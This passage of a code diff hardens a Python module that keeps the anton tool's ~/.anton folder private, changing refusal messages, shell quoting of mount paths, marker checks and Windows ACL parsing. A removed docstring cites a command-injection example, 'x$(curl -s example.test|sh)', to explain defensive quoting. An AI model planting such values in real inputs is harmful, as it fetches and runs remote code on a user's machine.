-    that makes everything in ``~/.anton`` the user's (`CHOWN_COMMAND`), and
-    then says to delete the link: once the user owns it, it is the user's
-    own link, which the one-time walk takes without reading where it leads.
-    """
+    """Ask for help replacing a redirect controlled by another account."""
     maker = "root" if uid == 0 else "an administrator"
     return PrivateFolderRefused(
         errno.EACCES,
         f"{shown} is a link {maker} made in ~/.anton, and another account owns or can change what it leads to, "
-        f"so anton won't use ~/.anton. Run {CHOWN_COMMAND} to make it yours, then delete {shown}",
+        "so anton won't use ~/.anton. Ask an administrator to verify and replace this link without changing the target",
         str(path),
     )
 
@@ -3600,7 +3632,7 @@ def _remove_folders_others_could_write(
     venvs and saved sessions in a folder of its own
     (`anton.core.backends.local.default_venvs_base`), so nothing in it runs.
     The walk that follows still refuses another account's entry it finds
-    there, and the start names root's folder with `CHOWN_COMMAND`, after
+    there, and the start names root's folder for repair, after
     which the next start removes it. Returns True when it passed a folder
     over this way, so the walk leaves no marker and the next start tries
     the removal again.
@@ -3884,14 +3916,13 @@ class StartRefused(PrivateFolderRefused):
 #: The start gate's refusal when another account's FUSE mount, whose top is
 #: ``top``, sits at, above or inside the folder ``folder``
 #: (`StartGate.refuse`). Each is shown in one line (`_shown_in_one_line`),
-#: and ``umount_top`` is ``top`` so shown, as one word for a POSIX shell, as
-#: ``shlex.quote`` writes it. cowork's ``startGateMessage`` and
+#: and the command uses the exact quoted top only when printable. cowork's ``startGateMessage`` and
 #: cowork-server's ``_START_REFUSED_ON_OTHERS_FUSE`` give the same words,
 #: with Cowork in place of anton, and show and quote the paths the same way.
 #: Each refusal below is the same in all three, under the same name.
 _START_REFUSED_ON_OTHERS_FUSE = (
     "anton won't start, because another account's FUSE mount at {top} sits at, above or inside {folder}, which "
-    "anton keeps private to you. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start "
+    "anton keeps private to you. Unmount it{umount_command}, or ask an administrator to, then start "
     "anton again"
 )
 
@@ -3901,11 +3932,11 @@ _START_REFUSED_ON_OTHERS_FUSE = (
 #: that entry (`_tops_the_listing_leaves_open`): the folder doesn't list the
 #: name or the top's own name byte for byte, lists a name that folds to the
 #: top's own name (`_fold_to_one_name`), or can't be listed. Each is shown,
-#: and ``umount_top`` quoted, as above.
+#: with the same restriction on printable paths as above.
 _START_REFUSED_BESIDE_OTHERS_FUSE = (
     "anton won't start, because another account's FUSE mount at {top} sits in a folder on the way to {folder}, "
     "which anton keeps private to you, and anton could not tell from that folder's listing that the way doesn't "
-    "lead onto it. Unmount it (sudo umount {umount_top}), or ask an administrator to, then start anton again"
+    "lead onto it. Unmount it{umount_command}, or ask an administrator to, then start anton again"
 )
 
 #: What the refusal above adds where the folder's listing worked, showed
@@ -3919,7 +3950,7 @@ _START_REFUSED_BESIDE_OTHERS_FUSE = (
 #: shown from the home folder, since ``shlex.quote`` writes a ``~`` as a
 #: name, and ``mkdir`` would then make a folder named ``~``.
 _START_REFUSED_MAKE_IT_INSTEAD = (
-    ". If {missing} isn't there yet, make it (mkdir {mkdir_missing}) and start anton again instead"
+    ". If {missing} isn't there yet, make it (mkdir -m 700 {mkdir_missing}) and start anton again instead"
 )
 
 #: The start gate's refusal when it can't read the mount table (`refuse_others_fuse_mounts_at_start`).
@@ -4143,11 +4174,11 @@ class StartGate:
             if top is not None:
                 shown_top = _shown_in_one_line(top)
                 words = _START_REFUSED_BESIDE_OTHERS_FUSE if reach.by_listing else _START_REFUSED_ON_OTHERS_FUSE
-                message = words.format(top=shown_top, umount_top=shlex.quote(shown_top), folder=shown_folder)
-                if reach.missing is not None:
-                    shown_missing = _shown_in_one_line(reach.missing)
+                command = f" (sudo umount {shlex.quote(top)})" if shown_top == top else ""
+                message = words.format(top=shown_top, umount_command=command, folder=shown_folder)
+                if reach.missing is not None and reach.missing.isprintable():
                     message += _START_REFUSED_MAKE_IT_INSTEAD.format(
-                        missing=shown_missing, mkdir_missing=shlex.quote(shown_missing)
+                        missing=reach.missing, mkdir_missing=shlex.quote(reach.missing)
                     )
                 raise StartRefused(errno.EACCES, message, top)
         if unseen is not None:
@@ -4371,19 +4402,7 @@ def _folded_name(name: str) -> str:
 
 
 def _shown_in_one_line(path: str) -> str:
-    """``path`` with each character that isn't printable, such as a newline, a tab or another control character, shown as ``?``.
-
-    The start gate's refusal is one line, and the top of a mount inside a
-    gated folder is a name another account chose, which Linux's mount table
-    may hold with a newline in it (`_unescaped_mount_path`). Printable is
-    ``str.isprintable``: anything but Unicode's "Other" and "Separator"
-    characters, the space excepted. The command the refusal gives names the
-    top as shown, quoted as ``shlex.quote`` quotes it, so a name such as
-    ``x$(curl -s example.test|sh)`` is one word to the shell and runs nothing
-    when the user pastes the command, and a top that held such a character
-    unmounts nothing either. cowork's ``shownInOneLine`` and cowork-server's
-    ``_shown_in_one_line`` show a path the same way.
-    """
+    """Display unsafe characters as question marks. Never use a lossy spelling in a shell command."""
     return "".join(character if character.isprintable() else "?" for character in path)
 
 
@@ -4889,21 +4908,25 @@ def _is_own_marker(*, folder: _TreeFolder, name: str, shown_from: Path, owners: 
         return False
 
 
-def _holds_own_marker(*, folder: _TreeFolder, name: str, shown_from: Path, owners: _Owners) -> bool:
+def _holds_own_marker(
+    *, folder: _TreeFolder, name: str, shown_from: Path, owners: _Owners, remove: bool = False
+) -> bool:
     """`_is_own_marker`'s test, raising the OSError of a read that fails, FileNotFoundError among them.
 
     `_drop_markers` needs the error: a marker it couldn't read may still
     count at the next visit.
     """
     st = folder.lstat(name)
-    if not stat.S_ISREG(st.st_mode) or st.st_nlink != 1:
+    if not stat.S_ISREG(st.st_mode) or st.st_nlink < 1:
+        return False
+    if st.st_nlink > 1 and not remove:
         return False
     shown = os.path.relpath(folder.path / name, shown_from)
     # The user's own only: a marker root made in ~/.anton is no marker either.
     if not owners.is_users(path=folder.entry(name), st=st, shown=shown, follow=False):
         return False
     shared_bits = stat.S_IMODE(st.st_mode) & (stat.S_IRWXG | stat.S_IRWXO)
-    if not _IS_WINDOWS and shared_bits and owners.recorded() and owners.modes_kept():
+    if st.st_nlink == 1 and not _IS_WINDOWS and shared_bits and owners.recorded() and owners.modes_kept():
         return False
     return _holds_marker_body(folder=folder, name=name, st=st)
 
@@ -4937,7 +4960,8 @@ def _write_marker(*, folder: _TreeFolder, marker: str, shown_from: Path, owners:
     that fails once the file exists, as on a full disk, removes that file, so
     the next walk writes the first name again.
     """
-    body = (_MarkerBody(tightened_at=datetime.now(timezone.utc)).model_dump_json(by_alias=True) + "\n").encode("ascii")
+    instant = datetime.now(timezone.utc).isoformat(timespec="milliseconds").replace("+00:00", "Z")
+    body = (_MarkerBody(tightenedAt=instant).model_dump_json(by_alias=True) + "\n").encode("ascii")
     flags = os.O_WRONLY | os.O_CREAT | os.O_EXCL | _O_NOFOLLOW | _O_CLOEXEC | _O_BINARY
     for name in _marker_names(marker):
         try:
@@ -5868,30 +5892,28 @@ def _acl_is_owner_only(*, path: Path, user_sid: str) -> bool:
     return sddl is not None and _sddl_is_owner_only(sddl=sddl, user_sid=user_sid)
 
 
-def windows_list_left_open(*, path: Path) -> bool:
-    """Whether the Windows folder ``path`` is known to be open to other accounts.
-
-    True when its own list could be read and isn't the owner-only one, and
-    on a volume that keeps no access lists. False when it is owner-only, and
-    when the list or the user's SID can't be read, so a caller that would
-    use an open folder as it is refuses one it can't tell about. The CLI asks
-    this of a Windows ``.anton`` as it asks a POSIX one's mode
-    (`anton.cli._used_as_it_is`).
-    """
-    if not _volume_keeps_acls(path=path):
-        return True
-    user_sid = _current_user_sid()
-    if not user_sid:
-        return False
-    sddl = _read_own_list(path=path)
-    return sddl is not None and not _sddl_is_owner_only(sddl=sddl, user_sid=user_sid)
+def _captured_acl(path: Path, raw: bytes) -> tuple[str, str] | None:
+    """Require one complete record for the expected directory. Preserve an optional byte order mark."""
+    try:
+        name, current, end = raw.decode("utf-16-le").split("\r\n")
+    except ValueError:
+        return None
+    if (
+        name.removeprefix("\ufeff").casefold() != path.name.casefold()
+        or end
+        or current.splitlines() != [current]
+        or _read_sddl(current) is None
+    ):
+        return None
+    return name, current
 
 
 def _read_own_list(*, path: Path) -> str | None:
-    """The folder's own list as SDDL, read with ``icacls /save`` (`_save_own_list`); None when it can't be read."""
+    """Return the verified DACL captured for this directory."""
     with _list_file() as saved:
         raw = _save_own_list(path=path, saved=saved)
-        return None if raw is None else raw.decode("utf-16", "replace")
+        record = _captured_acl(path, raw) if raw is not None else None
+        return record[1] if record is not None else None
 
 
 def _save_own_list(*, path: Path, saved: Path) -> bytes | None:
@@ -5978,9 +6000,10 @@ def _apply_owner_only_acl(*, path: Path, user_sid: str) -> None:
             raw = _save_own_list(path=path, saved=saved)
             if raw is None:
                 raise _list_not_applied(path=path, why="its current list could not be read")
-            name, _, current = raw.decode("utf-16-le", "replace").partition("\r\n")
-            if _read_sddl(current) is None and any(line.startswith("D:") for line in current.splitlines()):
+            record = _captured_acl(path, raw)
+            if record is None:
                 raise _list_not_applied(path=path, why="its current list could not be read whole")
+            name, current = record
             restored = f"{name}\r\n{owner_only_sddl(current=current, user_sid=user_sid)}\r\n"
             saved.write_bytes(restored.encode("utf-16-le"))
             result = _run_system_tool(icacls_restore_command(path=path, saved=saved))
@@ -6048,12 +6071,8 @@ def _replace_on_windows(*, win: _Win32, source: Path, target: Path) -> None:
     stay read-only. Where Windows doesn't take that flag, as before Windows
     10 1809, a read-only ``target`` is held open while it is replaced
     (`_replace_holding_the_old_file`), which keeps its other names read-only
-    too. Where Windows takes neither rename, as before Windows 10 1607 or on
-    a share, ``target`` loses its read-only attribute by its path for an
-    ``os.replace`` (`_replace_clearing_read_only`); the file's other names
-    then keep a file that is no longer read-only. A rename that fails
-    changes nothing, so ``os.replace`` then says why the file can't be
-    replaced, as it did before.
+    too. If neither rename is supported, only a file with one name can
+    have its read-only attribute cleared by path. Refuse other files.
     """
     ctypes = win.ctypes
     handle = win.kernel32.CreateFileW(
@@ -6126,10 +6145,9 @@ def _replace_holding_the_old_file(*, win: _Win32, moved: int, target: Path) -> b
             flags = _FILE_RENAME_FLAG_REPLACE_IF_EXISTS | _FILE_RENAME_FLAG_POSIX_SEMANTICS
             return _rename_by_handle(win=win, handle=moved, target=target, flags=flags)
         finally:
-            # Back on the old file, under whichever name it still has. Where
-            # Windows refuses, its other names stay writable, as they do
-            # after `_replace_clearing_read_only`.
-            _set_attributes_by_handle(win=win, handle=replaced, attributes=attributes)
+            # Always restore through the old handle, including when the rename failed.
+            if not _set_attributes_by_handle(win=win, handle=replaced, attributes=attributes):
+                raise ctypes.WinError(ctypes.get_last_error())
     finally:
         win.kernel32.CloseHandle(replaced)
 
@@ -6154,6 +6172,9 @@ def _replace_clearing_read_only(*, win: _Win32, source: Path, target: Path) -> N
     attributes = win.kernel32.GetFileAttributesW(opened)
     read_only = attributes != _INVALID_FILE_ATTRIBUTES and attributes & _FILE_ATTRIBUTE_READONLY
     if read_only:
+        st = os.lstat(opened)
+        if st.st_nlink != 1 or not stat.S_ISREG(st.st_mode) or _is_name_surrogate(st):
+            raise PermissionError(errno.EACCES, "Cannot preserve read-only attributes of another name", opened)
         cleared = attributes & ~_FILE_ATTRIBUTE_READONLY or _FILE_ATTRIBUTE_NORMAL
         if not win.kernel32.SetFileAttributesW(opened, cleared):
             raise ctypes.WinError(ctypes.get_last_error())
